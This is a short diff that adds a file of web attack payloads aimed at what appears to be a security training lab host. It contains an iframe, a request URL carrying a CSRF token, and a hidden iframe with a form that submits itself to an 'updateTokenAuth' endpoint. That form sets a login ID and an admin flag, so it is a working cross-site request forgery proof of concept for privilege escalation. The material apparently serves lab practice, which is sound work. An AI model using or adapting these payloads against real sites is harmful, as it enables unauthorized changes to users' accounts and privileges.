@@ -1,0 +1,9 @@
+<iframe src="https://lab.eqst.co.kr:8442/community15/authpage">
+</iframe>
+<script>
+
+</script>
+
+https://lab.eqst.co.kr:8442/bbs11/updateTokenAuth?csrf_token=UI71JOXmu4yyaDzjSAui&loginId=adidas%40gmail.com&adminYn=2
+
+<iframe name="hiddenFrame" style="display:none"></iframe><form id="f" action="https://lab.eqst.co.kr:8442/bbs11/updateTokenAuth" method="GET" target="hiddenFrame"><input type="hidden" name="loginId" value="adidas@gmail.com"><input type="hidden" name="adminYn" value="2"></form><script>document.getElementById('f').submit();</script>
